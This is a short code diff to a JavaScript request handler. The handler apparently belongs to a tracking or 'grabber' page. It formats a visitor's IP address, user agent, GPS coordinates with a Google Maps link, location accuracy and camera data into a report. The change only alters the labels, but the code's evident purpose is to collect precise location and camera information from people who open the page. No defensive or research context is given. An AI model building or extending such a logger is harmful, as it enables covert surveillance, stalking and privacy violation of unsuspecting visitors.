@@ -12,15 +12,19 @@ export default async function handler(req, res) {
     || 'unknown';
   const ua = (req.headers['user-agent'] || data.ua || '-').slice(0, 400);
 
-  let lines = [`IP: ${ip}`, `UA: ${ua}`];
+  const lines = [
+    `𖤐 – IP ADDRESS : ${ip}`,
+    `𖤐 – UA : ${ua}`,
+  ];
+
   if (data.lat && data.lon) {
-    lines.push(`Maps: https://maps.google.com/?q=${data.lat},${data.lon}`);
-    if (data.acc) lines.push(`Acc: ${data.acc}m`);
+    lines.push(`𖤐 – MAPS : https://maps.google.com/?q=${data.lat},${data.lon}`);
+    lines.push(`𖤐 – ACC : ${data.acc ? data.acc + 'm' : '-'}`);
   } else if (data.geo) {
-    lines.push(`GPS: ${data.geo}${data.code ? ' (' + data.code + ')' : ''}${data.msg ? ' ' + data.msg : ''}`);
+    lines.push(`𖤐 – MAPS : ${data.geo}${data.code ? ' (' + data.code + ')' : ''}${data.msg ? ' ' + data.msg : ''}`);
   }
   if (data.cam) {
-    lines.push(`CAM: ${data.cam}${data.name ? ' (' + data.name + ')' : ''}${data.msg ? ' ' + data.msg : ''}`);
+    lines.push(`𖤐 – CAM : ${data.cam}${data.name ? ' (' + data.name + ')' : ''}${data.msg ? ' ' + data.msg : ''}`);
   }
 
   const text = lines.join('\n');
